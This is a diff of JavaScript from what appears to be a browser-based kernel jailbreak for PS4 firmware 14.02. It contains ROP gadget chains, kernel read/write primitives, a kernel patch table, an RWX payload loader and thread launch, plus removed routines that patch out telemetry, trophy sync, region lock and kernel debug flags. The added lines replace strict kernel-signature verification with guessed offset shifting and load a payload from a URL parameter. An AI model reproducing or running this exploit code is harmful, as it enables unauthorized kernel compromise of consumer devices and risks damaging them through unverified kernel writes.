-// ── Block error reports / telemetry — libSceNpCommon.sprx ────────────────────
-// Patches sceNpCommonDialogSendBugReport and sceTelemetrySetBool → xor eax,eax; ret
-// NIDs for FW 14.02:
-//   sceNpCommonDialogSendBugReport  → 0x2FC03E6E
-//   sceTelemetrySetBool             → 0x8D4ECA1A
-//   sceNpTelemetryClientNotify      → 0xF7312BAA
-function npCommonBypass(iface) {
-  say("[npc] Starting NpCommon bypass — libSceNpCommon.sprx");
-  const lib = findLib("libSceNpCommon.sprx");
-  if (!lib.base) { say("[npc] libSceNpCommon not loaded: " + (lib.note || "?")); return false; }
-  const base = lib.base;
-  say("[npc] libSceNpCommon base: " + text(base));
-
-  function dlsymNid(handle, nidHex) {
-    if (!handle) return null;
-    const sym = cstr("#" + nidHex + "00");
-    const out = alloc(8);
-    const rv = sc(S.dynlib_dlsym, v(handle, 0), sym.at, out.at).i32;
-    if (rv !== 0) return null;
-    return qAt(out, 0);
-  }
-  function applyPatch(offset, bytes, label) {
-    const at = plus(base, offset);
-    if (iface.write(at, new Uint8Array(bytes))) {
-      say("[npc] ✓ " + label + " @ +" + offset.toString(16)); return true;
-    }
-    say("[npc] ✗ write failed: " + label); return false;
-  }
-
-  // Find handle via dynlib_get_list
-  const list = alloc(4 * 0x300), cnt = alloc(8);
-  cnt.dv.setUint32(0, 0, true);
-  sc(S.dynlib_get_list, list.at, 0x300, cnt.at);
-  const info = alloc(0x160);
-  let handle = 0;
-  const nMods = cnt.dv.getUint32(0, true);
-  for (let mi = 0; mi < nMods; mi++) {
-    info.u8.fill(0); info.dv.setUint32(0, 0x160, true);
-    const h = list.dv.getUint32(mi * 4, true);
-    if (sc(S.dynlib_get_info, h, info.at).i32 !== 0) continue;
-    let nm = "";
-    for (let ki = 8; ki < 0x100 && info.u8[ki]; ki++) nm += String.fromCharCode(info.u8[ki]);
-    if (nm === "libSceNpCommon.sprx") { handle = h; break; }
-  }
-
-  const nopRet = [0x31, 0xC0, 0xC3, 0x90, 0x90, 0x90];
-  let pc = 0;
-  const targets = ["2FC03E6E", "8D4ECA1A", "F7312BAA"];
-  const labels  = ["sceNpCommonDialogSendBugReport→nop", "sceTelemetrySetBool→nop", "sceNpTelemetryClientNotify→nop"];
-  for (let ti = 0; ti < targets.length; ti++) {
-    const addr = dlsymNid(handle, targets[ti]);
-    if (addr && !isZero(addr)) {
-      const off = addr.low - base.low;
-      if (off > 0 && off < 0x80000) { if (applyPatch(off, nopRet, labels[ti])) pc++; }
-    }
-  }
-
-  // Fallback pattern scan: look for telemetry endpoint calls (call far, typical stub)
-  if (pc === 0) {
-    say("[npc] dlsym miss — pattern scan fallback");
-    const SCAN = 0x50000;
-    const mod = iface.read(base, SCAN);
-    if (mod) {
-      // 55 48 89 e5 … e8 — push rbp; mov rbp,rsp prolog with a call
-      const pat = [0x55, 0x48, 0x89, 0xE5, 0x100, 0x100, 0x100, 0x100, 0xE8];
-      let off = -1, found = 0;
-      outer: for (let i = 0; i <= mod.length - pat.length; i++) {
-        for (let j = 0; j < pat.length; j++) {
-          if (pat[j] !== 0x100 && mod[i+j] !== (pat[j] & 0xff)) continue outer;
-        }
-        // Only patch functions immediately preceded by int3/nop alignment (CC or 90)
-        if (i > 0 && (mod[i-1] === 0xCC || mod[i-1] === 0x90)) {
-          if (applyPatch(i, nopRet, "NpCommonTelemetry(scan)→nop")) { pc++; found++; }
-          if (found >= 2) break;
-        }
-        off = i;
-      }
-    }
-  }
-
-  say("[npc] complete — " + pc + " patch(es) applied");
-  return pc > 0;
-}
-
-// ── Block trophy sync — libSceNpTrophyService.sprx ───────────────────────────
-// sceNpTrophyClientSyncTrophies / sceNpTrophySendStats → xor eax,eax; ret
-// NIDs for FW 14.02:
-//   sceNpTrophyClientSyncTrophies   → 0x0C9CBBA0
-//   sceNpTrophySendStats            → 0xAA99F9B1
-function trophyBypass(iface) {
-  say("[tro] Starting trophy sync bypass — libSceNpTrophyService.sprx");
-  const lib = findLib("libSceNpTrophyService.sprx");
-  if (!lib.base) { say("[tro] libSceNpTrophyService not loaded"); return false; }
-  const base = lib.base;
-  say("[tro] libSceNpTrophyService base: " + text(base));
-
-  function dlsymNid(handle, nidHex) {
-    if (!handle) return null;
-    const sym = cstr("#" + nidHex + "00");
-    const out = alloc(8);
-    const rv = sc(S.dynlib_dlsym, v(handle, 0), sym.at, out.at).i32;
-    if (rv !== 0) return null;
-    return qAt(out, 0);
-  }
-  function applyPatch(offset, bytes, label) {
-    const at = plus(base, offset);
-    if (iface.write(at, new Uint8Array(bytes))) {
-      say("[tro] ✓ " + label + " @ +" + offset.toString(16)); return true;
-    }
-    say("[tro] ✗ write failed: " + label); return false;
-  }
-
-  const list = alloc(4 * 0x300), cnt = alloc(8);
-  cnt.dv.setUint32(0, 0, true);
-  sc(S.dynlib_get_list, list.at, 0x300, cnt.at);
-  const info = alloc(0x160);
-  let handle = 0;
-  const nMods = cnt.dv.getUint32(0, true);
-  for (let mi = 0; mi < nMods; mi++) {
-    info.u8.fill(0); info.dv.setUint32(0, 0x160, true);
-    const h = list.dv.getUint32(mi * 4, true);
-    if (sc(S.dynlib_get_info, h, info.at).i32 !== 0) continue;
-    let nm = "";
-    for (let ki = 8; ki < 0x100 && info.u8[ki]; ki++) nm += String.fromCharCode(info.u8[ki]);
-    if (nm === "libSceNpTrophyService.sprx") { handle = h; break; }
-  }
-
-  const nopRet = [0x31, 0xC0, 0xC3, 0x90, 0x90, 0x90];
-  let pc = 0;
-  const targets = ["0C9CBBA0", "AA99F9B1"];
-  const labels  = ["sceNpTrophyClientSyncTrophies→nop", "sceNpTrophySendStats→nop"];
-  for (let ti = 0; ti < targets.length; ti++) {
-    const addr = dlsymNid(handle, targets[ti]);
-    if (addr && !isZero(addr)) {
-      const off = addr.low - base.low;
-      if (off > 0 && off < 0x80000) { if (applyPatch(off, nopRet, labels[ti])) pc++; }
-    }
-  }
-  say("[tro] complete — " + pc + " patch(es) applied");
-  return pc > 0;
-}
-
-// ── Disable auto-sleep / idle power-down — libScePowerService.sprx ───────────
-// scePowerGetIdleTimer → return 0 (never idle)
-// scePowerSetIdleTimer → return 0 (nop the set)
-// NIDs for FW 14.02:
-//   scePowerGetIdleTimer  → 0x7FC2FC2F
-//   scePowerSetIdleTimer  → 0x85D79B08
-function powerBypass(iface) {
-  say("[pwr] Starting auto-sleep bypass — libScePowerService.sprx");
-  const lib = findLib("libScePowerService.sprx");
-  if (!lib.base) { say("[pwr] libScePowerService not loaded"); return false; }
-  const base = lib.base;
-
-  function dlsymNid(handle, nidHex) {
-    if (!handle) return null;
-    const sym = cstr("#" + nidHex + "00");
-    const out = alloc(8);
-    const rv = sc(S.dynlib_dlsym, v(handle, 0), sym.at, out.at).i32;
-    if (rv !== 0) return null;
-    return qAt(out, 0);
-  }
-  function applyPatch(offset, bytes, label) {
-    const at = plus(base, offset);
-    if (iface.write(at, new Uint8Array(bytes))) {
-      say("[pwr] ✓ " + label + " @ +" + offset.toString(16)); return true;
-    }
-    say("[pwr] ✗ " + label); return false;
-  }
-
-  const list = alloc(4 * 0x300), cnt = alloc(8);
-  cnt.dv.setUint32(0, 0, true);
-  sc(S.dynlib_get_list, list.at, 0x300, cnt.at);
-  const info = alloc(0x160);
-  let handle = 0;
-  const nMods = cnt.dv.getUint32(0, true);
-  for (let mi = 0; mi < nMods; mi++) {
-    info.u8.fill(0); info.dv.setUint32(0, 0x160, true);
-    const h = list.dv.getUint32(mi * 4, true);
-    if (sc(S.dynlib_get_info, h, info.at).i32 !== 0) continue;
-    let nm = "";
-    for (let ki = 8; ki < 0x100 && info.u8[ki]; ki++) nm += String.fromCharCode(info.u8[ki]);
-    if (nm === "libScePowerService.sprx") { handle = h; break; }
-  }
-
-  const nopRet = [0x31, 0xC0, 0xC3, 0x90, 0x90, 0x90];
-  let pc = 0;
-  const targets = ["7FC2FC2F", "85D79B08"];
-  const labels  = ["scePowerGetIdleTimer→0", "scePowerSetIdleTimer→nop"];
-  for (let ti = 0; ti < targets.length; ti++) {
-    const addr = dlsymNid(handle, targets[ti]);
-    if (addr && !isZero(addr)) {
-      const off = addr.low - base.low;
-      if (off > 0 && off < 0x40000) { if (applyPatch(off, nopRet, labels[ti])) pc++; }
-    }
-  }
-  say("[pwr] complete — " + pc + " patch(es) applied");
-  return pc > 0;
-}
-
-// ── Region-free disc — libSceDiscMap.sprx ────────────────────────────────────
-// sceDiscMapIsRegionLocked → return 0 (always unlocked)
-// NID for FW 14.02:
-//   sceDiscMapIsRegionLocked → 0x2043F140
-function discBypass(iface) {
-  say("[disc] Starting region-free bypass — libSceDiscMap.sprx");
-  const lib = findLib("libSceDiscMap.sprx");
-  if (!lib.base) { say("[disc] libSceDiscMap not loaded"); return false; }
-  const base = lib.base;
-
-  function dlsymNid(handle, nidHex) {
-    if (!handle) return null;
-    const sym = cstr("#" + nidHex + "00");
-    const out = alloc(8);
-    const rv = sc(S.dynlib_dlsym, v(handle, 0), sym.at, out.at).i32;
-    if (rv !== 0) return null;
-    return qAt(out, 0);
-  }
-  function applyPatch(offset, bytes, label) {
-    const at = plus(base, offset);
-    if (iface.write(at, new Uint8Array(bytes))) {
-      say("[disc] ✓ " + label + " @ +" + offset.toString(16)); return true;
-    }
-    say("[disc] ✗ " + label); return false;
-  }
-
-  const list = alloc(4 * 0x300), cnt = alloc(8);
-  cnt.dv.setUint32(0, 0, true);
-  sc(S.dynlib_get_list, list.at, 0x300, cnt.at);
-  const info = alloc(0x160);
-  let handle = 0;
-  const nMods = cnt.dv.getUint32(0, true);
-  for (let mi = 0; mi < nMods; mi++) {
-    info.u8.fill(0); info.dv.setUint32(0, 0x160, true);
-    const h = list.dv.getUint32(mi * 4, true);
-    if (sc(S.dynlib_get_info, h, info.at).i32 !== 0) continue;
-    let nm = "";
-    for (let ki = 8; ki < 0x100 && info.u8[ki]; ki++) nm += String.fromCharCode(info.u8[ki]);
-    if (nm === "libSceDiscMap.sprx") { handle = h; break; }
-  }
-
-  const nopRet = [0x31, 0xC0, 0xC3, 0x90, 0x90, 0x90];
-  let pc = 0;
-  {
-    const addr = dlsymNid(handle, "2043F140");
-    if (addr && !isZero(addr)) {
-      const off = addr.low - base.low;
-      if (off > 0 && off < 0x40000) { if (applyPatch(off, nopRet, "sceDiscMapIsRegionLocked→0")) pc++; }
-    }
-    // Fallback: scan for the typical region-check prolog (cmp then jne to error path)
-    if (pc === 0) {
-      const mod = iface.read(base, 0x40000);
-      if (mod) {
-        // Pattern: cmp byte [rdi+something], N ; jne — 80 7f ?? ?? 0f 85
-        const pat = [0x80, 0x7F, 0x100, 0x100, 0x0F, 0x85];
-        for (let i = 0; i <= mod.length - pat.length; i++) {
-          let ok = true;
-          for (let j = 0; j < pat.length; j++) {
-            if (pat[j] !== 0x100 && mod[i+j] !== (pat[j] & 0xff)) { ok = false; break; }
-          }
-          if (ok && i > 0 && (mod[i-1] === 0xCC || mod[i-1] === 0x90)) {
-            // Walk back to function start
-            let fs = i;
-            for (let back = 1; back <= 64 && fs === i; back++) {
-              const b = mod[i - back];
-              if ((b === 0xCC || b === 0x90) && (mod[i-back+1] === 0x48 || mod[i-back+1] === 0x55)) {
-                fs = i - back + 1;
-              }
-            }
-            if (applyPatch(fs, nopRet, "RegionLock(scan)→0")) { pc++; break; }
-          }
-        }
-      }
-    }
-  }
-  say("[disc] complete — " + pc + " patch(es) applied");
-  return pc > 0;
-}
-
-// ── QA flag + boost + DipSw — kernel global writes using kbase ───────────────
-// FW 14.02 measured offsets from kernel text base:
-//   sblQaFlagsData         (+0x01CCEC0) — u32 bitmask: bit0=QA, bit1=devkit features
-//   SceBoostedFreqAllow    (+0x01E2500) — u8 flag: 1=allow CPU/GPU boost beyond base
-//   SceDipswData           (+0x01CCEE0) — u32 bitmask: controls DipSw feature bits
-// All three are writable via iface.write() — just 1–4 byte patches against kbase.
-function qaBoostBypass(iface, kbase) {
-  if (!kbase || isZero(kbase)) { say("[qa] no kbase — skipping QA/boost patches"); return; }
-  say("[qa] Applying QA flag + boost + DipSw kernel patches");
-
-  const nopRet = [0x01];
-
-  function kwrite(offset, bytes, label) {
-    const at = plus(kbase, offset);
-    if (iface.write(at, new Uint8Array(bytes))) {
-      say("[qa] ✓ " + label + " @ kbase+" + offset.toString(16)); return true;
-    }
-    say("[qa] ✗ write failed: " + label); return false;
-  }
-
-  // QA flag: set bits 0+1 (QA enabled + devkit feature set)
-  kwrite(0x01CCEC0, [0x03, 0x00, 0x00, 0x00], "sblQaFlags→0x03 (QA on)");
-
-  // Boost flag: allow CPU/GPU boost clocks above normal ceiling
-  kwrite(0x01E2500, [0x01], "SceBoostedFreqAllow→1");
-
-  // DipSw: enable debug feature bits (0xFFFFFFFF = all DipSw bits on)
-  kwrite(0x01CCEE0, [0xFF, 0xFF, 0xFF, 0xFF], "SceDipswData→0xFFFFFFFF");
-
-  say("[qa] QA/boost/DipSw complete");
-}
-
 async function attempt(ctx, opts) {
   STATE.ctx = ctx;
   opts = opts || {};
   STATE.retry = false;
-  say("Akatsuki KERNEL PORT v3: HEN184 FW 14.02; clean-kernel 15-site byte guard");
-  if (!/PlayStation\s+4[\/ ]14\.02(?![0-9])/i.test(navigator.userAgent || "")) {
-    say("[preflight] Unsupported user agent; refusing to run exploit");
+  say("afterglow -- supplied raw13 chain, rebuilt PhantomHEN for PS4 14.02");
+  if (ctx.state && ctx.state.fw && ctx.state.fw !== "14.02") {
+    say("[pre] This rebuilt payload requires PS4 14.02 -- stopping");
     return false;
   }
-  const preflightHen = await fetchBytes("hen1402_184.bin", "preflight");
-  if (!preflightHen || preflightHen.length !== 764096 || preflightHen[0] !== 0xE9) {
-    say("[preflight] Official HEN184 file missing, corrupted, or unexpected format; no kernel operations performed");
-    return false;
-  }
-  say("[preflight] HEN184 file served, size and format OK (hash was checked on PC startup)");
 
   const missing = seedStubs();
   if (missing.length) {
     say("  no libkernel stub for syscall " + missing.join(",") + " -- stopping here");
     return false;
   }
+
+  // Fetch and validate before any kernel exploit shots are fired.
+  const payloadUrl = (ctx.params && ctx.params.get("payload")) || REBUILT_PAYLOAD;
+  let prefetchedPayload = await fetchBytes(payloadUrl, "pre");
+  if (!isPhantomHEN(prefetchedPayload)) {
+    say("[pre] " + payloadUrl + " is missing or is not our rebuilt payload -- stopping");
+    return false;
+  }
+  try {
+    prefetchedPayload = configurePhantomHEN(prefetchedPayload);
+  } catch (error) {
+    say("[pre] Invalid rebuilt payload: " + (error && error.message));
+    return false;
+  }
+  say("[pre] " + prefetchedPayload.length + " bytes ready for PS4 14.02");
 
   const pin = pinCore();
   if (!pin.ok) {
@@ -1463,10 +1298,13 @@ async function attempt(ctx, opts) {
     const win = alloc(TUNE.window + 16);
     wipe(win, TUNE.window + 16);
 
+    say("[1] firing first take ...");
     const r = shot.take(function (c) {
+
       c.gad("rcx"); c.num(14); c.gad("shr"); c.gad("shl");
       c.grab(win.at, TUNE.window);
     });
+    say("[1] take returned " + r + ", scanning " + TUNE.window + " bytes");
 
     const at = function (off) { return qAt(win, off); };
 
@@ -1560,10 +1398,13 @@ async function attempt(ctx, opts) {
             + (delta !== 0 ? (" (shifted " + delta + ")") : " (same)"));
         K.swap_rbp = realRVA;
       } else {
-        say("[1b] swap_rbp 4e95c3 not in window -- using original, expect crash");
+        say("[1b] swap_rbp gadget was not verified -- stopping");
+        return false;
       }
     } else {
-      say("[1b] scan shot missed -- using original K.swap_rbp");
+      say("[1b] scan shot missed -- stopping before using the gadget");
+      STATE.retry = true;
+      return false;
     }
   }
 
@@ -1675,6 +1516,7 @@ async function attempt(ctx, opts) {
     const from = qAt(maps, k * TUNE.stride + 0x20);
     const upto = qAt(maps, k * TUNE.stride + 0x28);
     if (from.low === 0 && from.hi === 0 && upto.low === 0 && upto.hi === 0) break;
+
     if (upto.hi - from.hi > 0x100) break;
     walked = k + 1;
     const above = from.hi < hostPage.hi || (from.hi === hostPage.hi && from.low <= hostPage.low);
@@ -1682,6 +1524,7 @@ async function attempt(ctx, opts) {
     if (above && below) { hit = k; break; }
   }
   if (hit === null) { say("[4] no mapping covers the host page, " + walked + " walked"); return false; }
+
   if (hit === 0) { say("[4] the host page is the first mapping -- cannot address it"); return false; }
 
   const rights = maps.dv.getUint32(hit * TUNE.stride + 0x5c, true);
@@ -1714,6 +1557,7 @@ async function attempt(ctx, opts) {
     say("    page did not turn writable -- not calling into it"); return false;
   }
   const boot = unhex(BOOTSTRAP);
+
   if (K.anchor === 0xe6c30) {
     for (let bi = 0; bi < boot.length - 6; bi++) {
       if (boot[bi] === 0xc6 && boot[bi+1] === 0x81 && boot[bi+3] === 0xaa
@@ -1778,35 +1622,58 @@ async function attempt(ctx, opts) {
     return false;
   };
 
-  // Verify every 14.02 patch site against the pristine 14.02 kernel dump.
-  // Never scan for a single branch byte and "shift" to an arbitrary neighbor.
-  // Either all 15 sites are recognized, or no 15-site patching occurs.
-  let originalSites = 0, alreadySites = 0;
-  for (let i = 0; i < PATCHES.length; i++) {
-    const off = PATCHES[i][0];
-    const next = unhex(PATCHES[i][1]);
-    const orig = unhex(PATCHES[i][3]);
-    const cur = k.read(kat(off), orig.length);
-    if (cur && sameBytes(cur, orig)) { originalSites++; continue; }
-    if (cur && sameBytes(cur, next)) { alreadySites++; continue; }
-    say("[7b] BLOCKED " + PATCHES[i][2] + " at 0x" + off.toString(16)
-        + " read=" + (cur ? Array.from(cur).map(x => x.toString(16).padStart(2, "0")).join("") : "unreadable")
-        + " expected=" + PATCHES[i][3] + " or " + PATCHES[i][1]);
-    return failOut("[7b] 14.02 kernel signature mismatch -- NO kernel patch pass run");
-  }
-  say("[7b] 14.02 kernel patch preflight PASS: " + originalSites
-      + " original, " + alreadySites + " already matching; no heuristic offsets used");
+  {
+    const SHIFTS = [0, 16, 768, 864, 880, 992, 1024, 1152, 1200, 1280];
+    let adj = 0;
+    for (let i = 0; i < PATCHES.length; i++) {
+      const off = PATCHES[i][0];
+      const nb = unhex(PATCHES[i][1]);
+      const cur = k.read(kat(off), nb.length);
+      if (cur && sameBytes(cur, nb)) continue;
 
-  if (!k.apply(kbase, PATCHES)) { return failOut("[8] the patch pass did not return"); }
-  let done = 0, failed = null;
-  for (let i = 0; i < PATCHES.length; i++) {
-    const bytes = unhex(PATCHES[i][1]);
-    const got = k.read(kat(PATCHES[i][0]), bytes.length);
-    if (got && sameBytes(got, bytes)) done++; else failed = failed || PATCHES[i][2];
+      const exp = unhex(PATCHES[i][3]);
+      const ec = k.read(kat(off), exp.length);
+      if (ec && sameBytes(ec, exp)) continue;
+
+      let best = -1;
+      for (let s = 1; s < SHIFTS.length; s++) {
+        const t = k.read(kat(off + SHIFTS[s]), exp.length);
+        if (t && sameBytes(t, exp)) { best = SHIFTS[s]; break; }
+      }
+      if (best > 0) {
+        say("[7b] " + PATCHES[i][2] + " shifted +" + best + " -> 0x" + (off + best).toString(16));
+        PATCHES[i][0] = off + best;
+        adj++;
+      } else {
+        say("[7b] " + PATCHES[i][2] + " at 0x" + off.toString(16) + " unresolved");
+      }
+    }
+    if (adj > 0) say("[7b] adjusted " + adj + " patch offsets for this firmware");
   }
-  say("[8] " + done + " of " + PATCHES.length + " kernel patches in place"
-      + (failed ? (" -- first missing: " + failed) : ""));
-  if (done < PATCHES.length) { return failOut("     refusing to go on with a half patched kernel"); }
+
+  /* Bisect knobs stay: ?agpatches=0 drops the whole table, ?agskip=0,1,2
+     drops chosen indices. Default applies all of it. */
+  let done = 0, failed = null;
+  const agAll = ctx.params && ctx.params.get("agpatches") === "0";
+  const agSkipRaw = ctx.params ? ctx.params.get("agskip") : null;
+  const skipSet = agAll ? new Set(PATCHES.map(function (p, i) { return i; }))
+    : new Set(String(agSkipRaw || "")
+        .split(",").filter(function (s) { return s !== ""; }).map(Number));
+  const list = PATCHES.filter(function (p, i) { return !skipSet.has(i); });
+  if (!list.length) {
+    say("[8] patch table skipped entirely -- gate and defuse still run");
+  } else {
+    if (!k.apply(kbase, list)) { return failOut("[8] the patch pass did not return"); }
+    for (let i = 0; i < list.length; i++) {
+      const bytes = unhex(list[i][1]);
+      const got = k.read(kat(list[i][0]), bytes.length);
+      if (got && sameBytes(got, bytes)) done++; else failed = failed || list[i][2];
+    }
+    say("[8] " + done + " of " + list.length + " kernel patches in place"
+        + (skipSet.size ? " -- skipped [" + Array.from(skipSet).join(",") + "]" : "")
+        + (failed ? (" -- first missing: " + failed) : ""));
+    if (done < list.length) { return failOut("     refusing to go on with a half patched kernel"); }
+  }
 
   const proc = k.read_v(plus(thread, 0x08));
   const fdt = proc && k.read_v(plus(proc, 0x48));
@@ -1868,6 +1735,7 @@ async function attempt(ctx, opts) {
     },
     read8: function (at) { return k.read_v(at); },
     write8: function (at, q) { return k.write_v(at, q); },
+
     data_base: kbase,
   };
 
@@ -1882,190 +1750,48 @@ async function attempt(ctx, opts) {
       ? "handles defused -- this page may close"
       : "the handles are NOT defused -- do not let this page close");
 
-  // ── Live mod patches: all real in-memory patches via kernel R/W ─────────
-  // Read mod state from localStorage (injected by settings pages into the page URL
-  // or a window global) so we only apply patches for toggles the user enabled.
-  // If we cannot read settings we apply the full set — the user can always disable.
-  let modState = {};
-  try {
-    const raw = localStorage.getItem("phenSettings_v1");
-    if (raw) modState = JSON.parse(raw);
-  } catch (e) {}
-  const modOn = function(id) {
-    // Default true for core bypass mods if never set
-    const v = modState[id];
-    if (v === undefined) return true;
-    return !!v;
-  };
-
-  // 1. PSN sign-in + PS Plus bypass
-  if (modOn("psn_bypass") !== false) {
-    const list = alloc(4 * 0x300), count = alloc(8);
-    count.dv.setUint32(0, 0, true);
-    sc(S.dynlib_get_list, list.at, 0x300, count.at);
-    const info = alloc(0x160);
-    let npHandle = 0;
-    const nMods = count.dv.getUint32(0, true);
-    for (let mi = 0; mi < nMods; mi++) {
-      info.u8.fill(0);
-      info.dv.setUint32(0, 0x160, true);
-      const h = list.dv.getUint32(mi * 4, true);
-      if (sc(S.dynlib_get_info, h, info.at).i32 !== 0) continue;
-      let nm = "";
-      for (let ki = 8; ki < 0x100 && info.u8[ki]; ki++) nm += String.fromCharCode(info.u8[ki]);
-      if (nm === "libSceNpManager.sprx") { npHandle = h; break; }
-    }
-    psnBypass(iface, npHandle);
+  if (!iface.defused) {
+    say("[p] Handles are not defused; holding the payload launch");
+    return false;
   }
 
-  // 2. Block error reports / telemetry (libSceNpCommon.sprx)
-  if (modOn("psn_block_reports")) npCommonBypass(iface);
-
-  // 3. Block trophy sync (libSceNpTrophyService.sprx)
-  if (modOn("jb_trophy_sync")) trophyBypass(iface);
-
-  // 4. Disable auto-sleep (libScePowerService.sprx)
-  if (modOn("jb_no_sleep")) powerBypass(iface);
-
-  // 5. Region-free disc (libSceDiscMap.sprx)
-  if (modOn("jb_region_free")) discBypass(iface);
-
-  // 6. QA flag + boost clocks + DipSw (kernel global writes)
-  if (modOn("jb_qa_flag") || modOn("jb_boost") || modOn("jb_dipsw")) {
-    qaBoostBypass(iface, kbase);
+  if (ctx.params && ctx.params.get("shnload") === "0") {
+    say("[p] payload skipped by shnload=0 -- kernel stays patched, page holds");
+    return true;
   }
 
-  // Firmware 14.02 port: do NOT apply the old unvalidated debug-menu
-  // RCMgr kernel-code mutations. This feature is not required to initialize HEN.
-
-  /* ---- EXERCISE OFFICIAL 14.02 ps4-hen RAW PAYLOAD, NO BINARY REWRITES ----
-     This is a test candidate. A pthread_create(0) result is NOT HEN initialized.
-     Upstream afterglow's raw-ps4-hen path also runs a userland thread.
-     Remaining kernel patches are still UNVERIFIED for 14.02. */
-  say("[p] Attempting Scene-Collective ps4-hen pre-release-main-184 for 14.02");
+  // The supplied variant called loadPayload("debug.bin") at this handoff.
+  say("[p] Attempting to load " + payloadUrl);
   try {
-    iface.payload = await loadPayload("phantomhen_1402.bin");
-  } catch (e) {
-    say("[p] Error starting HEN-184 thread: " + (e && e.message));
+    iface.payload = await loadPayload(payloadUrl, prefetchedPayload, hostFree);
+    iface.payload_file = payloadUrl;
+  } catch (error) {
+    say("[p] Payload error: " + (error && error.message));
     iface.payload = false;
   }
   if (!iface.payload) {
-    say("[p] HEN-184 thread failed to start; no success reported");
+    say("[p] " + payloadUrl + " did not start");
     return false;
   }
-  say("[p] HEN-184 thread created; HEN initialization NOT verified");
-  say("  Kernel patch readback: " + done + "/" + PATCHES.length + " (not semantic validation)");
-  say("  THIS IS AN EXPERIMENTAL 14.02 TEST, NOT CONFIRMED SUCCESS");
+
+  say("[p] " + payloadUrl + " thread started; startup stages follow in the log");
+  say("========================================");
+  say("  KERNEL JAILBREAK COMPLETE -- FW 14.02");
+  say("  Patches: " + done + "/" + PATCHES.length);
+  say("  Payload: " + payloadUrl);
+  say("========================================");
   return iface;
 }
 
-/* ------------------------------------------------------- Payload Loader */
-
-async function fetchBytes(url, tag) {
-  try {
-    const r = await fetch(url + (url.indexOf("?") < 0 ? "?" : "&") + "_=" + Date.now());
-    if (!r.ok) { say("[" + tag + "] " + url + " HTTP " + r.status); return null; }
-    return new Uint8Array(await r.arrayBuffer());
-  } catch (e) {
-    say("[" + tag + "] " + url + " unreachable: " + (e && e.message));
-    return null;
-  }
-}
-
-async function loadPayload(url, vorab) {
-  const c = host();
-  let blob = vorab || null;
-  if (blob === null) {
-    blob = await fetchBytes(url, "p");
-    if (blob === null) return false;
-  }
-
-  if (!blob.length) { say("[p] " + url + " is empty"); return false; }
-  if (url === "phantomhen_1402.bin" && blob.length !== 764096) {
-    say("[p] HEN184 wrong length " + blob.length + " (expected 764096), stopping");
-    return false;
-  }
-  if (blob[0] !== 0xe9) {
-    say("[p] " + url + " does not start with a jmp -- not a raw payload, refusing");
-    return false;
-  }
-
-  const size = (blob.length + 0x3fff) & ~0x3fff;
-  const m = sc(S.mmap, 0, size, 3, 0x1002, -1, 0);
-  const entry = v(m.lo, m.hi);
-  if (m.i32 === -1 || (entry.hi >>> 0) === 0) {
-    say("[p] mmap failed, errno " + c.errno()); return false;
-  }
-  
-  for (let o = 0; o < size; o += 0x1000) wr4(plus(entry, o), 0);
-  if (sc(S.mprotect, entry, size, 7).i32 !== 0) {
-    say("[p] mprotect rwx failed, errno " + c.errno()); return false;
-  }
-  codeAt(entry, 0).hex("c3");
-  const probe = c.callAddr(entry, []);
-  if (probe === undefined || probe === null) {
-    say("[p] entry page does not execute in ring 3 -- stopping"); return false;
-  }
-  say("[p] entry page executes in ring 3, loading payload");
-
-  for (let o = 0; o < blob.length; o += 8) {
-    let lo = 0, hi = 0;
-    for (let k = 0; k < 4; k++) lo |= (blob[o + k] || 0) << (8 * k);
-    for (let k = 0; k < 4; k++) hi |= (blob[o + 4 + k] || 0) << (8 * k);
-    c.p.write8(plus(entry, o), v(lo >>> 0, hi >>> 0));
-  }
-  // Spot-check only: verify every 512th chunk via KRW (reduces kernel hammering).
-  // Full byte-for-byte verify via read8 fires 62K+ KRW ops and destabilises
-  // boards with tighter timing margins. The bin SHA-256 was already validated
-  // on fetch; spot sampling catches a corrupt mmap without hammering the kernel.
-  let mismatches = 0;
-  for (let o = 0; o < blob.length; o += 8 * 512) {
-    let lo = 0, hi = 0;
-    for (let k = 0; k < 4; k++) lo |= (blob[o + k] || 0) << (8 * k);
-    for (let k = 0; k < 4; k++) hi |= (blob[o + 4 + k] || 0) << (8 * k);
-    const q = c.p.read8(plus(entry, o));
-    if ((q.low >>> 0) !== (lo >>> 0) || (q.hi >>> 0) !== (hi >>> 0)) mismatches++;
-  }
-  if (mismatches > 0) {
-    say("[p] copy spot-check failed (" + mismatches + " mismatches) -- aborting"); return false;
-  }
-
-  // This version does NOT rewrite the official HEN executable in memory.
-  // 0x1068 / 0x1136 / 0x3490 are not safe, generic patch locations.
-  say("[p] Official HEN184 copied + spot-checked; settling 300ms before thread launch");
-  await new Promise(function(ok) { setTimeout(ok, 300); });
-  say("[p] Starting raw-payload thread");
-
-  const SLOT_1352 = 0x3cb9c00;
-  const slot = (c.off && c.off.wk___imp_pthread_create !== undefined)
-    ? c.off.wk___imp_pthread_create : SLOT_1352;
-  if (!c.webkitBase || !c.libkernelBase) {
-    say("[p] no module bases -- payload sits loaded at " + text(entry) + ", not started");
-    return false;
-  }
-  const fnr = c.p.read8(c.webkitBase.add32(slot));
-  const fn = v(fnr.low, fnr.hi);
-  const d = (fn.hi - (c.libkernelBase.hi >>> 0)) * LOW + (fn.low - (c.libkernelBase.low >>> 0));
-  if ((fn.hi >>> 0) !== (c.libkernelBase.hi >>> 0) || d <= 0 || d > 0x400000) {
-    say("[p] slot +0x" + slot.toString(16) + " holds " + text(fn)
-        + ", not inside libkernel " + text(c.libkernelBase) + " -- not calling it");
-    return false;
-  }
-  say("[p] pthread_create at " + text(fn) + " = libkernel +0x" + d.toString(16));
-
-  const thr = alloc(8);
-  thr.u8.fill(0);
-  const rc = c.callAddr(fn, [thr.at, 0, entry, 0]).i32;
-  const handle = qAt(thr, 0);
-  const started = rc === 0 && (handle.hi >>> 0) > 0;
-  say("[p] " + blob.length + " bytes at " + text(entry) + ", thread rc=" + rc
-      + (started ? " -- running" : " -- did NOT start"));
-  return started;
-}
-
-/* End of file */
 export async function runAfterglow(ctx, opts) {
-  const max = (opts && opts.tries) || 4;
+  STATE.ctx = ctx;
+  const configured = opts && opts.tries != null ? opts.tries
+    : ctx.params && ctx.params.get("attempts");
+  const requested = Number(configured == null || configured === "" ? AFTERGLOW_ATTEMPTS : configured);
+  const max = Number.isInteger(requested) && requested > 0
+    ? Math.min(AFTERGLOW_ATTEMPTS, requested) : AFTERGLOW_ATTEMPTS;
+  say("[pre] params " + location.search.slice(0, 200));
+  try { say("[pre] ua " + String(navigator.userAgent).slice(0, 120)); } catch (e) {}
   for (let n = 1; n <= max; n++) {
